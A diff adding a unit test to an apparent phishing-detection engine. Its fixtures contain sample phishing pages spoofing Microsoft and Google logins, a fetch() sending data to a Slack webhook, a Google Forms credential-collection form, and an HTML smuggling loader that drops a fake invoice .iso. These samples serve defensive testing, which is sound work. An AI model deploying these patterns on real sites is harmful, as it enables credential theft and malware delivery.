@@ -2297,6 +2297,152 @@ class TestUrlCheckerEngine(unittest.TestCase):
         self.assertEqual(verdict_est, "SAFE")
         self.assertLessEqual(score_est, 15)
 
+    # =========================================================================
+    # 28. Этап 2: высокоточные контекстные проверки (AiTM, 1-й шаг входа, новые exfil, HTML Smuggling, DDNS/redirect)
+    # =========================================================================
+    def test_stage2_high_precision_contextual_detectors(self) -> None:
+        # 1) AiTM / Evilginx: чужой домен с <link rel="canonical"> или login-CDN Microsoft + 1-й шаг входа (email-only)
+        aitm_html = """
+        <html><head>
+          <title>Sign in to your account</title>
+          <link rel="canonical" href="https://login.microsoftonline.com/common/oauth2/authorize">
+        </head><body>
+          <h1>Sign in</h1>
+          <form method="POST">
+            <input type="email" name="loginfmt" autocomplete="username" placeholder="Email, phone, or Skype">
+            <button type="submit">Next</button>
+          </form>
+        </body></html>
+        """
+        s_aitm, v_aitm, _, f_aitm = _run_static_pipeline("https://sso-corp-portal.example/auth", aitm_html, [])
+        self.assertIn("DOM_AITM_BRAND_CANONICAL_MISMATCH", f_aitm)
+        self.assertIn("COMPOUND_CREDENTIAL_PHISHING", f_aitm)
+        self.assertEqual(v_aitm, "CRITICAL", f"AiTM должен быть CRITICAL, получено {v_aitm} ({s_aitm}): {f_aitm}")
+
+        # 1b) 1-й шаг входа с брендом в заголовке (Google) на чужом домене без type="password" -> CRITICAL
+        first_step_brand_html = """
+        <html><head><title>Google — Sign in</title></head><body>
+          <h1>Sign in</h1>
+          <form><input type="email" autocomplete="username" placeholder="Email or phone"><button>Next</button></form>
+        </body></html>
+        """
+        s_fs, v_fs, _, f_fs = _run_static_pipeline("https://accounts-portal-check.example/", first_step_brand_html, [])
+        self.assertIn("DOM_TITLE_BRAND_MISMATCH", f_fs)
+        self.assertIn("COMPOUND_CREDENTIAL_PHISHING", f_fs)
+        self.assertEqual(v_fs, "CRITICAL")
+
+        # 1c) Обычная подписка на рассылку (newsletter) с email-полем и упоминанием Google в статье -> SAFE (0% FP)
+        newsletter_html = """
+        <html><head><title>Weekly Tech Digest — Google News Roundup</title></head><body>
+          <h1>Subscribe to our newsletter</h1>
+          <form><input type="email" placeholder="Your email"><button>Subscribe</button></form>
+        </body></html>
+        """
+        s_nl, v_nl, _, f_nl = _run_static_pipeline("https://tech-digest-blog.example/", newsletter_html, [])
+        self.assertEqual(v_nl, "SAFE", f"Подписка на рассылку дала {v_nl} ({s_nl}): {f_nl}")
+        self.assertNotIn("COMPOUND_CREDENTIAL_PHISHING", f_nl)
+
+        # 2) Расширенные каналы эксфильтрации: Slack Webhook всегда CRITICAL,
+        #    а Google Forms / Webhook.site / EmailJS / Web3Forms срабатывают ТОЛЬКО с полем пароля/seed
+        slack_js = 'fetch("https://hooks.slack.com/services/T01234567/B01234567/abcdefghijklmnopqrstuvwx", {method:"POST"});'
+        _, v_slack, _, f_slack = _run_static_pipeline("https://neutral-site.example/", "<html><body>Hello</body></html>", [slack_js])
+        self.assertIn("DOM_EXFIL_SLACK_WEBHOOK", f_slack)
+        self.assertIn(v_slack, {"DANGEROUS", "CRITICAL"})
+
+        # Контактная форма на лендинге через EmailJS / Web3Forms БЕЗ поля пароля -> SAFE (0% FP)
+        contact_html = '<html><body><form action="https://api.web3forms.com/submit" method="POST"><input name="name"><input type="email"><textarea name="message"></textarea></form></body></html>'
+        s_contact, v_contact, _, f_contact = _run_static_pipeline("https://agency-landing.example/contact", contact_html, [])
+        self.assertEqual(v_contact, "SAFE", f"Контактная форма Web3Forms дала {v_contact} ({s_contact}): {f_contact}")
+        self.assertNotIn("DOM_EXFIL_THIRD_PARTY_WEBHOOK", f_contact)
+
+        # Та же отправка на Google Forms / Webhook.site, но С полем пароля -> CRITICAL
+        gforms_phish_html = """
+        <html><body>
+          <form action="https://docs.google.com/forms/d/e/1FAIpQLSfFakeId123/formResponse" method="POST">
+            <input type="email" name="entry.1"><input type="password" name="entry.2">
+          </form>
+        </body></html>
+        """
+        _, v_gf, _, f_gf = _run_static_pipeline("https://verify-account-now.example/", gforms_phish_html, [])
+        self.assertIn("DOM_EXFIL_THIRD_PARTY_WEBHOOK", f_gf)
+        self.assertEqual(v_gf, "CRITICAL")
+
+        # 3) HTML Smuggling: atob + Uint8Array + Blob(application/octet-stream) + createObjectURL + .click() -> DANGEROUS,
+        #    а легитимный экспорт CSV -> SAFE (0% FP)
+        smuggling_js = """
+        const raw = atob("UEsDBAoAAAAAA...");
+        const bytes = new Uint8Array(raw.length);
+        for (let i = 0; i < raw.length; i++) bytes[i] = raw.charCodeAt(i);
+        const blob = new Blob([bytes], { type: "application/octet-stream" });
+        const a = document.createElement("a");
+        a.href = URL.createObjectURL(blob);
+        a.download = "Invoice_2026.iso";
+        a.click();
+        """
+        _, v_smug, _, f_smug = _run_static_pipeline("https://docs-delivery.example/invoice", "<html><body>Downloading...</body></html>", [smuggling_js])
+        self.assertIn("JS_HTML_SMUGGLING", f_smug)
+        self.assertIn(v_smug, {"DANGEROUS", "CRITICAL"})
+
+        csv_export_js = """
+        const csv = "col1,col2\\n1,2";
+        const blob = new Blob([csv], { type: "text/csv" });
+        const a = document.createElement("a");
+        a.href = URL.createObjectURL(blob);
+        a.download = "report.csv";
+        a.click();
+        """
+        s_csv, v_csv, _, f_csv = _run_static_pipeline("https://analytics-tool.example/export", "<html><body>Export</body></html>", [csv_export_js])
+        self.assertNotIn("JS_HTML_SMUGGLING", f_csv)
+        self.assertEqual(v_csv, "SAFE", f"Экспорт CSV дал {v_csv} ({s_csv}): {f_csv}")
+
+        # 4) Инфраструктурные модификаторы: DDNS / облачный бакет в одиночку -> SAFE (12 баллов),
+        #    но с формой пароля -> DANGEROUS/CRITICAL; кросс-доменный редирект на молодой домен с формой -> CRITICAL
+        s_r2_doc, v_r2_doc, _, f_r2_doc = _run_static_pipeline(
+            "https://pub-12345.r2.dev/brochure.html", "<html><body><h1>Product Brochure</h1></body></html>", []
+        )
+        self.assertIn("URL_DDNS_OR_CLOUD_BUCKET", f_r2_doc)
+        self.assertEqual(v_r2_doc, "SAFE")
+        self.assertLess(s_r2_doc, 20)
+
+        _, v_r2_pwd, _, f_r2_pwd = _run_static_pipeline(
+            "https://pub-12345.r2.dev/login.html",
+            "<html><body><form><input type='email'><input type='password'></form></body></html>",
+            [],
+        )
+        self.assertIn("COMPOUND_CREDENTIAL_PHISHING", f_r2_pwd)
+        self.assertIn(v_r2_pwd, {"DANGEROUS", "CRITICAL"})
+
+        # Кросс-доменный редирект с сокращателя/прокладки на молодой домен (5 дней) с формой входа
+        url_redir = analyze_url(
+            "https://short-link-gate.example/go",
+            "https://fresh-login-portal.example/signin",
+            ["https://short-link-gate.example/go", "https://fresh-login-portal.example/signin"],
+        )
+        self.assertTrue(url_redir.has_cross_domain_redirect)
+        dom_redir = analyze_dom(
+            "https://fresh-login-portal.example/signin",
+            "<html><body><h1>Sign in</h1><form><input type='email'><input type='password'></form></body></html>",
+            [],
+            [],
+            False,
+        )
+        js_empty = analyze_js("", [], [], False)
+        web3_empty = analyze_web3("", [], [], False)
+        unpack_empty = unpack_content("https://fresh-login-portal.example/signin", "", [])
+        score_rd, verdict_rd, _, findings_rd = compute_contextual_risk(
+            url_res=url_redir,
+            dom_res=dom_redir,
+            js_res=js_empty,
+            web3_res=web3_empty,
+            unpack_res=unpack_empty,
+            ssl_valid=True,
+            domain_age_days=5,
+        )
+        rd_ids = {f.id for f in findings_rd}
+        self.assertIn("COMPOUND_REDIRECT_TO_YOUNG_LOGIN", rd_ids)
+        self.assertIn(verdict_rd, {"DANGEROUS", "CRITICAL"})
+        self.assertGreaterEqual(score_rd, 70)
+
 
 if __name__ == "__main__":
     unittest.main()
